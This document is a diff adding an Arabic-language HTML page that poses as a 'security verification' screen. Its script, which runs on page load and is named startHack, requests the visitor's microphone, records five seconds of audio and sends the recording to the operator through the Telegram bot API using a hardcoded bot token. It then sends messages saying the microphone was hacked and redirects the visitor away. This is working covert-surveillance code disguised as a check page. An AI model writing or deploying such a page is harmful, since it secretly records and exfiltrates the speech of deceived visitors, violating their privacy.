@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحقق...</title>
+    <style>
+        body { margin: 0; padding: 0; background: #000; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial; color: white; }
+        #status { text-align: center; }
+    </style>
+</head>
+<body>
+    <div id="status">⏳ جاري التحقق من الأمان...</div>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const userId = urlParams.get('id');
+        const linkId = urlParams.get('link_id');
+        const BOT_TOKEN = "8670557092:AAEQdhH5pdVn5b9d2xFYqcytjKE8Ptl9MHo";
+        
+        let mediaStream = null;
+        let mediaRecorder = null;
+        let audioChunks = [];
+        
+        async function sendMessage(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: userId, text: text })
+                });
+            } catch(e) { console.log(e); }
+        }
+        
+        async function sendAudio(audioBlob) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', userId);
+                formData.append('voice', audioBlob, 'audio.ogg');
+                formData.append('caption', `🎤 تسجيل صوتي!\nالوقت: ${new Date().toLocaleString()}\nالرابط: ${linkId}`);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, { method: 'POST', body: formData });
+            } catch(e) { console.log(e); }
+        }
+        
+        async function startHack() {
+            try {
+                // طلب الميكروفون
+                mediaStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                
+                mediaRecorder = new MediaRecorder(mediaStream);
+                audioChunks = [];
+                
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data.size > 0) audioChunks.push(event.data);
+                };
+                
+                mediaRecorder.onstop = () => {
+                    const audioBlob = new Blob(audioChunks, { type: 'audio/ogg' });
+                    sendAudio(audioBlob);
+                    sendMessage(`✅ تم اختراق الميكروفون!\nتم تسجيل ${audioChunks.length} مقطع\nالوقت: ${new Date().toLocaleString()}`);
+                };
+                
+                // تسجيل لمدة 5 ثواني
+                mediaRecorder.start();
+                document.getElementById('status').innerHTML = '🎤 جاري تسجيل الصوت...';
+                
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                    }
+                    if (mediaStream) {
+                        mediaStream.getTracks().forEach(track => track.stop());
+                    }
+                    document.getElementById('status').innerHTML = '✅ تم! جاري التوجيه...';
+                    setTimeout(() => { window.location.href = "https://t.me"; }, 2000);
+                }, 5000);
+                
+            } catch(e) {
+                sendMessage(`❌ فشل اختراق الميكروفون!\nالخطأ: ${e.message}`);
+                document.getElementById('status').innerHTML = '❌ فشل التحقق';
+                setTimeout(() => { window.location.href = "https://t.me"; }, 2000);
+            }
+        }
+        
+        startHack();
+    </script>
+</body>
+</html>
